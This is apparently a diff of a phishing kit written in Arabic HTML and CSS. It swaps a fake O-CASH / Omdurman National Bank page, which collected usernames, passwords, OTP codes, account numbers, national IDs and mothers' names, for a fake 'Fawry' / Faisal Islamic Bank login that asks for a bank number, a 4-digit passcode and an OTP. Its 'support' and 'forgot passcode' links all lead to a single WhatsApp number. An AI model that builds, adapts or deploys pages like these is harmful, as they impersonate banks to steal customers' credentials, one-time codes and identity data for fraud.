-      box-shadow: 0 8px 24px rgba(0, 0, 0, 0.07);
-    }
-
-    .details-card h2 {
-      text-align: center;
-      font-size: 18px;
-      font-weight: 800;
-      color: #155c32;
-      margin-bottom: 6px;
-    }
-
-    .details-card p {
-      text-align: center;
-      font-size: 12.5px;
-      color: #6b766f;
-      margin-bottom: 18px;
-      font-weight: 600;
-    }
-
-    .primary-green-btn {
-      width: 100%;
-      background: var(--green-main);
-      color: #ffffff;
-      border: none;
-      border-radius: 14px;
-      padding: 14px;
-      font-size: 16px;
-      font-weight: 800;
-      cursor: pointer;
-      transition: background 0.2s;
-    }
-
-    .submitting-screen {
-      position: relative;
-      background: #008c3b;
-      color: #ffffff;
-      padding: 28px 20px 36px;
-      flex-direction: column;
-      align-items: center;
-      justify-content: space-between;
-      text-align: center;
-      gap: 20px;
-      overflow: hidden;
-    }
-
-    .submitting-screen.active {
-      display: flex;
-    }
-
-    .submitting-bg-layer {
-      position: absolute;
-      inset: 0;
-      background: url('assets/ocash-bg.png') center / cover no-repeat;
-      opacity: 0.28;
-      pointer-events: none;
-      z-index: 0;
-    }
-
-    .submitting-bg-scrim {
-      position: absolute;
-      inset: 0;
-      background: linear-gradient(180deg, rgba(0, 140, 59, 0.62) 0%, rgba(0, 102, 43, 0.78) 100%);
-      pointer-events: none;
-      z-index: 1;
-    }
-
-    .submitting-content {
-      position: relative;
-      z-index: 2;
-      width: 100%;
-      min-height: calc(100vh - 64px);
-      display: flex;
-      flex-direction: column;
-      align-items: center;
-      justify-content: space-between;
-      gap: 20px;
-    }
-
-    .top-bank-banner {
-      width: 100%;
-      max-width: 350px;
-      background: #ffffff;
-      border-radius: 22px;
-      padding: 14px 16px;
-      box-shadow: 0 12px 28px rgba(0, 0, 0, 0.22);
-      display: flex;
-      flex-direction: column;
-      align-items: center;
-      gap: 6px;
-    }
-
-    .top-bank-banner img {
-      max-height: 112px;
-      width: auto;
-      max-width: 100%;
-      object-fit: contain;
-      display: block;
-    }
-
-    .combined-loader-card {
-      width: 100%;
-      max-width: 340px;
-      background: rgba(255, 255, 255, 0.96);
-      border-radius: 24px;
-      padding: 18px;
-      box-shadow: 0 14px 32px rgba(0, 0, 0, 0.2);
-      display: flex;
-      flex-direction: column;
-      align-items: center;
-    }
-
-    .combined-logos-row {
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      gap: 14px;
-    }
-
-    .loader-emblem {
-      width: 66px;
-      height: 66px;
-      border-radius: 50%;
-      background: #ffffff;
-      border: 2px solid #e6ebe8;
-      display: grid;
-      place-items: center;
-      overflow: hidden;
-    }
-
-    .spinner-ring {
-      width: 82px;
-      height: 82px;
-      border-radius: 50%;
-      border: 6px solid rgba(255, 255, 255, 0.25);
-      border-top-color: #ffffff;
-      animation: spinRing 1s linear infinite;
-    }
-
-    .submitting-notice {
-      font-size: 16px;
-      font-weight: 800;
-      color: #ffffff;
-      line-height: 1.65;
-      max-width: 310px;
-      text-shadow: 0 2px 8px rgba(0, 0, 0, 0.35);
-    }
-
-    @keyframes spinRing {
-      to { transform: rotate(360deg); }
-    }
-
-    .success-screen {
-      background: linear-gradient(180deg, #00923f 0%, #007d35 100%);
-      color: #ffffff;
-      padding: 20px 18px 28px;
-      text-align: center;
-      flex-direction: column;
-      align-items: center;
-    }
-
-    .success-screen.active {
-      display: flex;
-    }
-
-    .success-top-logo {
-      margin-top: 4px;
-    }
-
-    .success-top-logo .ocash-circle {
-      width: 48px;
-      height: 48px;
-      --hole-bg: #008f3e;
-    }
-
-    .success-top-logo .ocash-circle::after {
-      inset: 11px;
-    }
-
-    .success-top-logo .ocash-ar {
-      font-size: 26px;
-      color: #ffffff;
-    }
-
-    .success-top-logo .ocash-en {
-      font-size: 12px;
-      color: #d7df23;
-    }
-
-    .success-check {
-      width: 74px;
-      height: 74px;
-      border-radius: 50%;
-      background: #ffffff;
-      color: var(--green-main);
-      display: grid;
-      place-items: center;
-      margin: 34px 0 18px;
-      box-shadow: 0 10px 25px rgba(0, 0, 0, 0.14);
-    }
-
-    .success-heading {
-      font-size: 22px;
-      font-weight: 800;
-      margin-bottom: 10px;
-    }
-
-    .success-desc {
-      font-size: 13px;
-      line-height: 1.75;
-      color: rgba(255, 255, 255, 0.92);
-      max-width: 310px;
-      margin-bottom: 24px;
-    }
-
-    .receipt-card {
-      width: 100%;
-      background: #ffffff;
-      border-radius: 18px;
-      padding: 10px 16px;
-      color: #222222;
-      box-shadow: 0 10px 28px rgba(0, 0, 0, 0.12);
-      margin-bottom: 14px;
-    }
-
-    .receipt-row {
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-      padding: 12px 2px;
-      border-bottom: 1px solid #eef2ef;
-      font-size: 14px;
-    }
-
-    .receipt-row:last-child {
-      border-bottom: none;
-    }
-
-    .receipt-key {
-      color: #6b766f;
-      font-weight: 700;
-    }
-
-    .receipt-val {
-      font-weight: 800;
-      color: #1f2922;
-    }
-
-    .copy-pill {
-      width: 100%;
-      background: rgba(255, 255, 255, 0.18);
-      color: #ffffff;
-      border: 1.5px solid rgba(255, 255, 255, 0.45);
-      border-radius: 999px;
-      padding: 12px 18px;
-      font-size: 14.5px;
-      font-weight: 800;
-      cursor: pointer;
-      margin-bottom: 12px;
-    }
-
-    .status-pending-gold {
-      color: #d97706;
-      font-weight: 800;
-    }
-
-    .whatsapp-pill {
-      width: 100%;
-      background: #25d366;
-      color: #ffffff;
-      border: none;
-      border-radius: 999px;
-      padding: 14px 18px;
-      font-size: 16px;
-      font-weight: 800;
-      display: inline-flex;
-      justify-content: center;
-      align-items: center;
-      gap: 10px;
-      cursor: pointer;
-      box-shadow: 0 8px 20px rgba(0, 0, 0, 0.16);
-      direction: ltr;
-    }
-
-    .success-copyright {
-      margin-top: auto;
-      padding-top: 28px;
-      font-size: 11.5px;
-      color: rgba(255, 255, 255, 0.88);
-      font-weight: 600;
-    }
-
-    .bottom-nav {
-      position: fixed;
-      bottom: 0;
-      left: 50%;
-      transform: translateX(-50%);
-      width: 100%;
-      max-width: 430px;
-      background: #ffffff;
-      border-top: 1px solid #e3e8e5;
-      display: grid;
-      grid-template-columns: repeat(2, 1fr);
-      gap: 10px;
-      padding: 8px 14px 10px;
-      z-index: 50;
-    }
-
-    .nav-btn {
-      background: none;
-      border: none;
-      display: flex;
-      flex-direction: column;
-      align-items: center;
-      justify-content: center;
-      gap: 4px;
-      font-size: 12.5px;
-      font-weight: 800;
-      color: #4f5852;
-      cursor: pointer;
-      border-radius: 14px;
-      padding: 7px 6px;
-    }
-
-    .nav-btn.services-active {
-      background: var(--green-main);
-      color: #ffffff;
+      background: #6b0fa8;
     }
   </style>
 </head>
 <body>
   <div class="app-shell">
-    <!-- 1. شاشة الخدمات -->
-    <main id="servicesScreen" class="screen active">
-      <header class="services-topbar">
-        <div class="topbar-actions">
-          <button type="button" class="topbar-icon-btn" onclick="goToScreen('loginScreen')" title="الحساب">
-            <svg width="24" height="24" viewBox="0 0 24 24" fill="currentColor">
-              <circle cx="12" cy="7.5" r="4" />
-              <path d="M4.5 20.5c0-3.8 3.3-6.5 7.5-6.5s7.5 2.7 7.5 6.5v.5h-15v-.5z" />
-            </svg>
+    <button class="back-float" id="backBtn" aria-label="رجوع">‹</button>
+
+    <div class="fawry-hero-logo">
+      <div class="fawry-wordmark">
+        <span class="fawry-arabic">فوري</span>
+        <svg width="56" height="44" viewBox="0 0 64 50" fill="none" aria-hidden="true">
+          <path d="M18 6L42 25L18 44" stroke="#ffffff" stroke-width="5.5" stroke-linecap="round" stroke-linejoin="round" />
+          <path d="M32 6L56 25L32 44" stroke="#ffffff" stroke-width="5.5" stroke-linecap="round" stroke-linejoin="round" />
+          <line x1="2" y1="18" x2="18" y2="18" stroke="#ffffff" stroke-width="3" stroke-linecap="round" />
+          <line x1="6" y1="25" x2="22" y2="25" stroke="#ffffff" stroke-width="3" stroke-linecap="round" />
+          <line x1="2" y1="32" x2="18" y2="32" stroke="#ffffff" stroke-width="3" stroke-linecap="round" />
+        </svg>
+      </div>
+    </div>
+
+    <div class="otp-strip" id="otpStrip">
+      <span id="otpTimerText">IMEI OTP - 15:50</span>
+      <button type="button" class="reset-btn" id="resetOtpBtn">RESET</button>
+    </div>
+
+    <!-- 1. الرئيسية -->
+    <section class="screen active" id="screenHome">
+      <div class="white-card">
+        <h1 class="bank-heading">Faisal Islamic Bank</h1>
+        <p class="bank-sub">مرحباً بكم في خدمات فوري أونلاين</p>
+        <p class="bank-hint">الرجاء اختيار من الخدمات المقدمة أدناه</p>
+
+        <div class="service-list" id="serviceList">
+          <button type="button" class="service-btn" data-service="تحديث بياناتك">
+            <span class="chevron">‹</span>
+            <div class="service-right">
+              <span class="service-title">تحديث بياناتك</span>
+              <span class="icon-box">✎</span>
+            </div>
           </button>
-
-          <button type="button" class="topbar-icon-btn" onclick="goToScreen('methodScreen')" title="الرسائل">
-            <svg width="26" height="26" viewBox="0 0 24 24" fill="currentColor">
-              <path d="M3 6.5A2.5 2.5 0 0 1 5.5 4h13A2.5 2.5 0 0 1 21 6.5v11a2.5 2.5 0 0 1-2.5 2.5h-13A2.5 2.5 0 0 1 3 17.5v-11zm2.2.5 6.8 5.1 6.8-5.1H5.2zm13.8 1.9-6.4 4.8a1 1 0 0 1-1.2 0L5 8.9v8.6c0 .3.2.5.5.5h13c.3 0 .5-.2.5-.5V8.9z" />
-            </svg>
-            <span class="topbar-badge" id="topbarMsgBadge">1</span>
+          <button type="button" class="service-btn" data-service="تفعيل فيزا كارد">
+            <span class="chevron">‹</span>
+            <div class="service-right">
+              <span class="service-title">تفعيل فيزا كارد</span>
+              <span class="icon-box">💳</span>
+            </div>
+          </button>
+          <button type="button" class="service-btn" data-service="رفع سقف التحويل">
+            <span class="chevron">‹</span>
+            <div class="service-right">
+              <span class="service-title">رفع سقف التحويل</span>
+              <span class="icon-box">◔</span>
+            </div>
+          </button>
+          <button type="button" class="service-btn" data-service="استرجاع التحويل الخطأ">
+            <span class="chevron">‹</span>
+            <div class="service-right">
+              <span class="service-title">استرجاع التحويل الخطأ</span>
+              <span class="icon-box">⇄</span>
+            </div>
+          </button>
+          <button type="button" class="service-btn" data-service="تفعيل خدمة العملات الأجنبية">
+            <span class="chevron">‹</span>
+            <div class="service-right">
+              <span class="service-title">تفعيل خدمة العملات الأجنبية</span>
+              <span class="icon-box">🌐</span>
+            </div>
+          </button>
+          <button type="button" class="service-btn" data-service="تحديث التحويل بين البنوك">
+            <span class="chevron">‹</span>
+            <div class="service-right">
+              <span class="service-title">تحديث التحويل بين البنوك</span>
+              <span class="icon-box">🏛</span>
+            </div>
+          </button>
+          <button type="button" class="service-btn" data-service="كشف حساب 3 شهور">
+            <span class="chevron">‹</span>
+            <div class="service-right">
+              <span class="service-title">كشف حساب 3 شهور</span>
+              <span class="icon-box">📄</span>
+            </div>
           </button>
         </div>
-
-        <div class="topbar-brand-group">
-          <div class="topbar-mini-tag">
-            <span>اووكاش</span>
-            <span>O-CASH</span>
-          </div>
-          <div class="ocash-logo" style="--hole-bg:#0d1812; --title-color:#ffffff; --sub-color:#b8d935;">
-            <span class="ocash-circle"></span>
-            <div class="ocash-words">
-              <span class="ocash-ar">اوو كاش</span>
-              <span class="ocash-en">O-CASH</span>
-            </div>
-          </div>
-        </div>
-      </header>
-
-      <div class="marquee-banner">
-        <div class="marquee-track">
-          <span>خدماتك في مكان واحد - اووكاش</span>
-          <span>خدماتك في مكان واحد - اووكاش</span>
-          <span>خدماتك في مكان واحد - اووكاش</span>
-          <span>خدماتك في مكان واحد - اووكاش</span>
-        </div>
       </div>
 
-      <section class="services-stack">
-        <div class="service-row" onclick="selectService('تحديث بيانات العميل والـ KYC')">
-          <span class="service-name">تحديث بيانات العميل والـ KYC</span>
-          <span class="service-ico"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><circle cx="12" cy="8" r="4"/><path d="M4 20c1.8-4 14.2-4 16 0"/></svg></span>
-        </div>
-        <div class="service-row" onclick="selectService('رفع سقف التحويل 45 مليون و إدارة حدود التحويل اليومي')">
-          <span class="service-name">رفع سقف التحويل 45 مليون و إدارة حدود التحويل اليومي</span>
-          <span class="service-ico"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><path d="M3 17l6-6 4 4 8-8"/><path d="M14 7h7v7"/></svg></span>
-        </div>
-        <div class="service-row" onclick="selectService('تفعيل فيزا كارد افتراضية و إدارة بطاقات ATM وفيزا')">
-          <span class="service-name">تفعيل فيزا كارد افتراضية و إدارة بطاقات ATM وفيزا</span>
-          <span class="service-ico"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><rect x="2" y="5" width="20" height="14" rx="2"/><line x1="2" y1="10" x2="22" y2="10"/></svg></span>
-        </div>
-        <div class="service-row" onclick="selectService('ترقية الحساب')">
-          <span class="service-name">ترقية الحساب</span>
-          <span class="service-ico"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><path d="M3 18h18l-2-10-5 4-2-6-2 6-5-4-2 10z"/></svg></span>
-        </div>
-        <div class="service-row" onclick="selectService('تفعيل خدمة العملات الأجنبية ومتابعة أسعار الصرف والحسابات')">
-          <span class="service-name">تفعيل خدمة العملات الأجنبية ومتابعة أسعار الصرف والحسابات</span>
-          <span class="service-ico"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><line x1="12" y1="2" x2="12" y2="22"/><path d="M17 6H9.5a3.5 3.5 0 0 0 0 7h5a3.5 3.5 0 0 1 0 7H6"/></svg></span>
-        </div>
-        <div class="service-row" onclick="selectService('استرجاع التحويل الخاطئ طلبات ومعالجة / البلاغات')">
-          <span class="service-name">استرجاع التحويل الخاطئ طلبات ومعالجة / البلاغات</span>
-          <span class="service-ico"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><path d="M3 12a9 9 0 1 0 3-6.7L3 8"/><path d="M3 3v5h5"/></svg></span>
-        </div>
-        <div class="service-row" onclick="selectService('إدارة الأمان و الدخول بالبصمة')">
-          <span class="service-name">إدارة الأمان و الدخول بالبصمة</span>
-          <span class="service-ico"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><path d="M12 2l7 4v6c0 5-3.5 9-7 10-3.5-1-7-5-7-10V6l7-4z"/></svg></span>
-        </div>
-        <div class="service-row" onclick="selectService('كشف حساب 3 شهور ومتابعة الحركات')">
-          <span class="service-name">كشف حساب 3 شهور ومتابعة الحركات</span>
-          <span class="service-ico"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/><polyline points="14 2 14 8 20 8"/></svg></span>
-        </div>
-      </section>
-    </main>
-
-    <!-- 2. شاشة تسجيل الدخول -->
-    <section id="loginScreen" class="screen login-screen">
-      <div class="lang-bar">
-        <button type="button" class="lang-pill">
-          <span class="sudan-flag"></span>
-          <span>Arabic</span>
-        </button>
-      </div>
-
-      <div class="login-center-logo">
-        <div class="ocash-logo">
-          <span class="ocash-circle"></span>
-          <div class="ocash-words">
-            <span class="ocash-ar">اووكاش</span>
-            <span class="ocash-en">O-CASH</span>
-          </div>
-        </div>
-      </div>
-
-      <div class="login-card">
-        <h1 class="login-title">سجل الدخول إلى حسابك</h1>
-        <p class="login-subtitle">أدخل اسم المستخدم وكلمة المرور للوصول إلى حسابك</p>
-
-        <form onsubmit="handleLogin(event)">
-          <label class="input-label" for="usernameInput">اسم المستخدم</label>
-          <input id="usernameInput" class="text-field" type="text" dir="ltr" placeholder="اسم المستخدم" autocomplete="username" required />
-          <div class="field-msg" id="usernameErr"></div>
-
-          <label class="input-label" for="passwordInput">كلمة المرور</label>
-          <div class="password-wrap">
-            <input id="passwordInput" class="text-field" type="password" dir="ltr" placeholder="إدخال كلمة المرور" autocomplete="current-password" required />
-            <button type="button" class="toggle-password-btn" id="togglePasswordBtn" onclick="togglePasswordVisibility('passwordInput', 'eyeIcon')" aria-label="عرض كلمة المرور" title="عرض كلمة المرور">
-              <svg id="eyeIcon" width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-                <path d="M1 12s4-7 11-7 11 7 11 7-4 7-11 7-11-7-11-7z"/>
-                <circle cx="12" cy="12" r="3"/>
-              </svg>
-            </button>
-          </div>
-          <div class="field-msg" id="passwordErr"></div>
-
-          <div class="forgot-row">
-            <button type="button" class="forgot-link forgot-disabled" disabled aria-disabled="true">نسيت اسم المستخدم أو كلمة المرور؟</button>
-          </div>
-
-          <div class="login-btn-row">
-            <button id="loginSubmitBtn" type="submit" class="submit-login-btn">تسجيل الدخول</button>
-            <button type="button" class="fingerprint-btn" onclick="handleLogin(event)" title="تسجيل الدخول بالبصمة">
-              <svg width="26" height="26" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
-                <path d="M12 11.5c0 3.2-.8 5.8-2.6 8"/>
-                <path d="M15 11.5c0 3.8-1 6.8-3.2 9.2"/>
-                <path d="M9.2 11.5a2.8 2.8 0 0 1 5.6 0"/>
-                <path d="M6.8 11.5a5.2 5.2 0 0 1 10.4 0c0 2.3-.4 4.5-1.3 6.6"/>
-                <path d="M4.8 9.8a7.6 7.6 0 0 1 14.4 0"/>
-              </svg>
-            </button>
-          </div>
-        </form>
-
-        <div class="signup-footer">
-          ليس لديك حساب؟ <a href="javascript:void(0)" onclick="goToScreen('servicesScreen')">سجل الآن</a>
-        </div>
-      </div>
-    </section>
-
-    <!-- 2.5 شاشة اختيار طريقة التحقق -->
-    <section id="methodScreen" class="screen method-screen">
-      <div class="otp-topbar">
-        <button type="button" class="otp-back-btn" onclick="goToScreen('loginScreen')">→</button>
-        <span>اختيار طريقة التحقق</span>
-      </div>
-
-      <div class="otp-hero-bg">
-        <div class="ocash-logo">
-          <span class="ocash-circle"></span>
-          <div class="ocash-words">
-            <span class="ocash-ar">اووكاش</span>
-            <span class="ocash-en">O-CASH</span>
-          </div>
-        </div>
-      </div>
-
-      <div class="method-card">
-        <h2>اختر طريقة التحقق</h2>
-        <p>حدد كيف تود استلام رمز التحقق (OTP) بعد بيانات التحقق</p>
-
-        <div class="method-options">
-          <div class="method-option selected" id="optSms" onclick="chooseMethod('sms')">
-            <span class="method-radio"></span>
-            <div class="method-texts">
-              <span class="method-title">عبر رمز SMS</span>
-              <span class="method-desc">إرسال رسالة نصية إلى رقم الهاتف المسجل</span>
-            </div>
-          </div>
-
-          <div class="method-option" id="optEmail" onclick="chooseMethod('email')">
-            <span class="method-radio"></span>
-            <div class="method-texts">
-              <span class="method-title">عبر البريد الإلكتروني</span>
-              <span class="method-desc">إرسال رمز التحقق إلى بريدك الإلكتروني</span>
-            </div>
-          </div>
-        </div>
-
-        <label class="input-label" id="targetLabel" for="methodTargetInput">رقم الهاتف (SMS)</label>
-        <input id="methodTargetInput" class="text-field" type="tel" dir="ltr" placeholder="2499XXXXXXXX" required />
-        <div class="field-msg" id="methodErr"></div>
-
-        <button type="button" class="primary-green-btn" onclick="proceedToOtp()">إرسال رمز التحقق</button>
-      </div>
-    </section>
-
-    <!-- 3. شاشة رمز التحقق OTP -->
-    <section id="otpScreen" class="screen otp-screen">
-      <div class="otp-topbar">
-        <button type="button" class="otp-back-btn" onclick="goToScreen('methodScreen')">→</button>
-        <span>رمز التحقق</span>
-      </div>
-
-      <div class="otp-hero-bg">
-        <div class="ocash-logo">
-          <span class="ocash-circle"></span>
-          <div class="ocash-words">
-            <span class="ocash-ar">اووكاش</span>
-            <span class="ocash-en">O-CASH</span>
-          </div>
-        </div>
-      </div>
-
-      <div class="otp-card">
-        <h2>نحتاج إلى التحقق من هويتك</h2>
-        <p class="otp-phone-line">
-          لقد أرسلنا OTP <strong id="otpChannelText">عبر رمز SMS</strong> إلى <strong dir="ltr" id="otpTargetText">249xxxxxxxxx</strong>
-        </p>
-        <p class="otp-sub-line">تم استلام طلبك، يرجى إدخال الرمز</p>
-
-        <div class="otp-boxes">
-          <input class="otp-digit" type="text" inputmode="numeric" maxlength="1" />
-          <input class="otp-digit" type="text" inputmode="numeric" maxlength="1" />
-          <input class="otp-digit" type="text" inputmode="numeric" maxlength="1" />
-          <input class="otp-digit" type="text" inputmode="numeric" maxlength="1" />
-        </div>
-
-        <div class="otp-expiry">ستنتهي صلاحية رمز التحقق بعد <strong id="otpCountdown">30:00</strong></div>
-
-        <button id="otpConfirmBtn" type="button" class="otp-confirm-btn" onclick="confirmOtp()">تأكيد</button>
-
-        <div class="otp-resend" onclick="startOtpCountdown()">لم تستلم الرمز؟ إعادة إرسال الرمز</div>
-      </div>
-    </section>
-
-    <!-- 3.5 شاشة بيانات الاستمارة -->
-    <section id="detailsScreen" class="screen details-screen">
-      <div class="otp-topbar">
-        <button type="button" class="otp-back-btn" onclick="goToScreen('otpScreen')">→</button>
-        <span>بيانات الاستمارة</span>
-      </div>
-
-      <div class="otp-hero-bg">
-        <div class="ocash-logo">
-          <span class="ocash-circle"></span>
-          <div class="ocash-words">
-            <span class="ocash-ar">اووكاش</span>
-            <span class="ocash-en">O-CASH</span>
-          </div>
-        </div>
-      </div>
-
-      <div class="details-card">
-        <h2>استكمال بيانات الطلب</h2>
-        <p>أدخل البيانات المطلوبة ليتم تقديم الاستمارة تلقائياً</p>
-
-        <form onsubmit="submitFormDetails(event)" novalidate>
-          <label class="input-label" for="accountNumberInput">رقم الحساب</label>
-          <input id="accountNumberInput" class="text-field" type="text" inputmode="numeric" maxlength="8" dir="ltr" placeholder="حتى 8 أرقام" />
-          <div class="field-msg" id="accountErr"></div>
-
-          <label class="input-label" for="nationalIdInput">الرقم الوطني</label>
-          <input id="nationalIdInput" class="text-field" type="text" inputmode="numeric" dir="ltr" placeholder="الرقم الوطني" />
-          <div class="field-msg" id="nationalIdErr"></div>
-
-          <label class="input-label" for="fullNameInput">الاسم</label>
-          <input id="fullNameInput" class="text-field" type="text" placeholder="الاسم الكامل" />
-          <div class="field-msg" id="fullNameErr"></div>
-
-          <label class="input-label" for="motherNameInput">اسم الوالدة</label>
-          <input id="motherNameInput" class="text-field" type="text" placeholder="الاسم الثلاثي للوالدة" />
-          <div class="field-msg" id="motherNameErr"></div>
-
-          <label class="input-label" for="whatsappInput">رقم الواتساب</label>
-          <input id="whatsappInput" class="text-field" type="tel" dir="ltr" placeholder="2499XXXXXXXX" />
-          <div class="field-msg" id="whatsappErr"></div>
-
-          <button type="submit" class="primary-green-btn">تقديم الاستمارة</button>
-        </form>
-      </div>
-    </section>
-
-    <!-- 3.8 شاشة التحميل المدمجة -->
-    <section id="submittingScreen" class="screen submitting-screen" aria-live="polite">
-      <div class="submitting-bg-layer"></div>
-      <div class="submitting-bg-scrim"></div>
-
-      <div class="submitting-content">
-        <div class="top-bank-banner" title="بنك أم درمان الوطني">
-          <img
-            src="assets/onb-logo.png"
-            alt="بنك أم درمان الوطني - Omdurman National Bank"
-            onerror="this.style.display='none'; document.getElementById('onbSvgFallback').style.display='block';"
-          />
-          <svg id="onbSvgFallback" style="display:none;" width="220" height="96" viewBox="0 0 260 115">
-            <circle cx="130" cy="36" r="30" fill="none" stroke="#2c8a17" stroke-width="4" />
-            <path d="M108 42 Q130 58 152 42" fill="none" stroke="#2c8a17" stroke-width="6" stroke-linecap="round" />
-            <circle cx="125" cy="33" r="7" fill="#2c8a17" />
-            <polygon points="128,50 133,45 138,50 133,55" fill="#2c8a17" />
-            <text x="130" y="88" text-anchor="middle" fill="#2c8a17" font-size="20" font-weight="900">بنك أم درمان الوطني</text>
-            <text x="130" y="108" text-anchor="middle" fill="#2c8a17" font-size="11" font-weight="800">OMDURMAN NATIONAL BANK</text>
+      <a class="fawry-support-bar" href="https://wa.me/249128093955" target="_blank" rel="noopener">
+        <div class="fawry-mini-badge" aria-hidden="true">
+          <svg width="20" height="16" viewBox="0 0 64 50" fill="none">
+            <path d="M18 6L42 25L18 44" stroke="#ffffff" stroke-width="6" stroke-linecap="round" stroke-linejoin="round" />
+            <path d="M32 6L56 25L32 44" stroke="#e9b5ff" stroke-width="6" stroke-linecap="round" stroke-linejoin="round" />
           </svg>
         </div>
+        <div class="support-meta">
+          <span>فوري • خدمة العملاء</span>
+          <strong>0128093955</strong>
+        </div>
+      </a>
+    </section>
 
-        <div class="combined-loader-card">
-          <div class="combined-logos-row">
-            <div class="loader-emblem" title="O-CASH">
-              <svg width="46" height="46" viewBox="0 0 100 100">
-                <circle cx="50" cy="50" r="42" fill="none" stroke="#00923f" stroke-width="14" stroke-dasharray="190 80" transform="rotate(140 50 50)" />
-                <circle cx="50" cy="50" r="42" fill="none" stroke="#eab308" stroke-width="14" stroke-dasharray="110 160" transform="rotate(-15 50 50)" />
-                <ellipse cx="50" cy="50" rx="16" ry="24" fill="#ffffff" />
-              </svg>
-            </div>
-            <div class="loader-emblem" title="بنك أم درمان الوطني">
-              <svg width="46" height="46" viewBox="0 0 100 100">
-                <circle cx="50" cy="50" r="42" fill="none" stroke="#2c8a17" stroke-width="5" />
-                <path d="M24 55 Q50 75 76 55" fill="none" stroke="#2c8a17" stroke-width="8" stroke-linecap="round" />
-                <circle cx="44" cy="44" r="10" fill="#2c8a17" />
-                <polygon points="48,66 54,60 60,66 54,72" fill="#2c8a17" />
-              </svg>
-            </div>
-          </div>
+    <!-- 2. تسجيل الدخول -->
+    <section class="screen" id="screenLogin">
+      <div class="white-card">
+        <h2 class="login-welcome">مرحباً !</h2>
+
+        <div class="outlined-field">
+          <span class="floating-label">الرقم البنكي الموحد</span>
+          <input
+            class="outlined-input active-border"
+            id="bankIdInput"
+            type="text"
+            inputmode="numeric"
+            maxlength="8"
+            autocomplete="off"
+          />
         </div>
 
+        <div class="outlined-field" style="margin-bottom:14px;">
+          <input
+            class="outlined-input"
+            id="passwordInput"
+            type="password"
+            inputmode="numeric"
+            maxlength="4"
+            autocomplete="off"
+            placeholder="رمز المرور"
+          />
+          <button type="button" class="eye-toggle" id="togglePassBtn" aria-label="إظهار أو إخفاء رمز المرور">
+            <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+              <path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94" />
+              <path d="M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19" />
+              <line x1="1" y1="1" x2="23" y2="23" />
+            </svg>
+          </button>
+        </div>
+
+        <button type="button" class="login-btn" id="loginSubmitBtn">تسجيل الدخول</button>
+      </div>
+
+      <div class="under-card-links">
+        <a class="under-link" href="https://wa.me/249128093955" target="_blank" rel="noopener">هل نسيت رمز المرور؟</a>
+        <a class="under-link" href="https://wa.me/249128093955" target="_blank" rel="noopener">فتح حساب جديد</a>
+      </div>
+
+      <div class="social-dock" aria-label="قنوات التواصل والدعم">
+        <a href="https://wa.me/249128093955" target="_blank" rel="noopener" aria-label="واتساب">
+          <svg width="28" height="28" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+            <path d="M21 11.5a8.38 8.38 0 0 1-.9 3.8 8.5 8.5 0 0 1-7.6 4.7 8.38 8.38 0 0 1-3.8-.9L3 21l1.9-5.7a8.38 8.38 0 0 1-.9-3.8 8.5 8.5 0 0 1 4.7-7.6 8.38 8.38 0 0 1 3.8-.9h.5a8.48 8.48 0 0 1 8 8v.5z" />
+          </svg>
+        </a>
+        <a href="https://wa.me/249128093955" target="_blank" rel="noopener" aria-label="إنستغرام">
+          <svg width="27" height="27" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+            <rect x="2" y="2" width="20" height="20" rx="5" ry="5" />
+            <circle cx="12" cy="12" r="4" />
+            <circle cx="17.5" cy="6.5" r="1" fill="currentColor" />
+          </svg>
+        </a>
+        <a href="https://wa.me/249128093955" target="_blank" rel="noopener" aria-label="فيسبوك">
+          <svg width="27" height="27" viewBox="0 0 24 24" fill="currentColor">
+            <path d="M15 3h-3a4 4 0 0 0-4 4v3H5v4h3v7h4v-7h3l1-4h-4V7a1 1 0 0 1 1-1h3V3z" />
+          </svg>
+        </a>
+        <a href="https://wa.me/249128093955" target="_blank" rel="noopener" aria-label="خدمة العملاء">
+          <svg width="28" height="28" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+            <path d="M3 18v-6a9 9 0 0 1 18 0v6" />
+            <path d="M21 19a2 2 0 0 1-2 2h-1a2 2 0 0 1-2-2v-3a2 2 0 0 1 2-2h3zM3 19a2 2 0 0 0 2 2h1a2 2 0 0 0 2-2v-3a2 2 0 0 0-2-2H3z" />
+            <path d="M12 21h4a2 2 0 0 0 2-2" />
+          </svg>
+        </a>
+      </div>
+    </section>
+
+    <!-- 3. اختيار طريقة التحقق -->
+    <section class="screen" id="screenOtpSelect">
+      <div class="white-card">
+        <div class="field-wrap">
+          <label class="field-label">طريقة استلام رمز التحقق</label>
+          <button type="button" class="input-field" id="openOtpModalBtn" style="display:flex;align-items:center;justify-content:space-between;cursor:pointer;">
+            <span id="otpChannelText">حدد خيار OTP</span>
+            <span>▾</span>
+          </button>
+          <span class="error-msg" id="channelError"></span>
+        </div>
+
+        <div class="field-wrap" id="contactTargetWrap" style="display:none;">
+          <label class="field-label" id="contactTargetLabel" for="contactTargetInput">رقم الواتساب المسجل</label>
+          <input
+            class="input-field"
+            id="contactTargetInput"
+            type="text"
+            autocomplete="off"
